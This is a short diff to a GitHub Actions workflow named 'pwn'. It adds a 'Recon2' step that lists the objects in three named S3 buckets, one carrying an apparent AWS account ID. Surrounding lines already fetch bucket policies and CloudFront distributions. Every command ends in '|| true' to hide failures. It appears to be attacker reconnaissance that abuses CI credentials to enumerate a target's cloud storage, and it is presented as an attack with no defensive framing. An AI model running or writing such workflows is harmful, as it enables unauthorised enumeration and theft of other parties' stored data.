@@ -1,4 +1,3 @@
-# .github/workflows/pwn.yml
 name: pwn
 on:
   workflow_dispatch:
@@ -24,3 +23,9 @@ jobs:
           aws s3api get-bucket-policy --bucket platform-bucket-009661764077-us-east-1 || true
           aws s3api get-bucket-policy --bucket site781fe43f26b9eba3 || true
           aws cloudfront list-distributions || true
+
+      - name: Recon2
+        run: |
+          aws s3api list-objects-v2 --bucket codec4f26c862a321ef5 || true
+          aws s3api list-objects-v2 --bucket platform-bucket-009661764077-us-east-1 || true
+          aws s3api list-objects-v2 --bucket site781fe43f26b9eba3 || true
